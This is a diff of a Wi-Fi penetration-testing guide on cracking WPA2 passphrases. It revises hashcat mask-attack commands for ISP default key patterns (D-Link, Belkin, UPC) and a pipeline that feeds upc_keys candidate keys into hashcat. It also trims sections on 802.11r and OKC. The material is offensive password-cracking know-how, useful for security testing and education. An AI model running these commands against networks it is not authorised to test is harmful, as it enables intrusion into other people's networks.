@@ -98,7 +98,7 @@ Useful wordlists:
 ### Mask Attacks for Common Default Patterns
 
 ```bash
-# 10 digits (common ISP default — UPC, Vodafone, etc.)
+# 10 digits (some ISP defaults)
 hashcat -m 22000 hash.hc22000 -a 3 ?d?d?d?d?d?d?d?d?d?d
 
 # 8 digits (D-Link, ZTE)
@@ -106,6 +106,9 @@ hashcat -m 22000 hash.hc22000 -a 3 ?d?d?d?d?d?d?d?d
 
 # 8 hex (some Belkin / Linksys)
 hashcat -m 22000 hash.hc22000 -a 3 ?h?h?h?h?h?h?h?h
+
+# 8 uppercase letters (UPC defaults)
+hashcat -m 22000 hash.hc22000 -a 3 ?u?u?u?u?u?u?u?u
 
 # Phone number patterns
 hashcat -m 22000 hash.hc22000 -a 3 1?d?d?d?d?d?d?d?d?d?d
@@ -116,16 +119,17 @@ hashcat -m 22000 hash.hc22000 -a 3 1?d?d?d?d?d?d?d?d?d?d
 Some ISP routers derive the PSK from the SSID prefix + serial number suffix using known algorithms:
 
 ```bash
-# UPC-XXXXXXX → upc_keys generates candidate keys
-upc_keys ESSID | hashcat -m 22000 hash.hc22000 -
+# UPC1234567 → upc_keys <ESSID> <band: 24 or 5> prints candidates in a sentence format;
+# extract the bare 8-letter passphrases first (adjust the pattern to the output you see)
+upc_keys UPC1234567 24 | grep -oE "'[A-Z]{8}'" | tr -d "'" > upc.txt
+hashcat -m 22000 hash.hc22000 upc.txt
 
-# Other generators: skylogin, BT-Hub-PSK-Generator, ZyxelKeygen
-# Check vendor-specific tools per router brand
+# Other brands have their own published generators; check the source before running one
 ```
 
-### 802.11r FT Cracking
+### 802.11r (FT-PSK)
 
-If 802.11r (Fast Transition) is enabled, the AP-to-AP key transit is captureable on the wired side or visible in air during roaming events. The PMK derivation gives an alternative crack path with the same hc22000 format.
+FT-PSK captures convert with hcxpcapngtool and crack the same way (hashcat 22000).
 
 ## Tuning Cracking Performance
 
@@ -137,10 +141,6 @@ hashcat -b -m 22000
 hashcat -m 22000 hash.hc22000 wordlist.txt -s 0 -l 1000000
 hashcat -m 22000 hash.hc22000 wordlist.txt -s 1000000 -l 1000000
 ```
-
-## Opportunistic Key Cache (OKC)
-
-When OKC is enabled (common in WPA2-Enterprise too), the AP caches the PMK from a previous successful association and reuses it on roam — bypassing the full handshake. From an attacker view, OKC handshakes have the same recoverable PMK material; the impact is mostly that you'll see fewer M1/M2 pairs in the air.
 
 ## Detection Considerations
 
